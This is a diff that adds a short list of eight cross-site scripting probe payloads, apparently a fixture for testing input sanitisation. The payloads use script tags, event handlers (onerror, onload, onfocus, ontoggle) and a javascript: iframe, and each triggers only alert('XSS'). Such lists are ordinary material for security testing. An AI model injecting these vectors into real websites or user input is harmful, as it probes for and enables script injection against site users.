@@ -1,0 +1,8 @@
+<script>alert('XSS')</script>
+<img src=x onerror=alert('XSS')>
+<svg onload=alert('XSS')>
+'"--><script>alert('XSS')</script>
+<body onload=alert('XSS')>
+<iframe src="javascript:alert('XSS')">
+<input autofocus onfocus=alert('XSS')>
+<details open ontoggle=alert('XSS')>
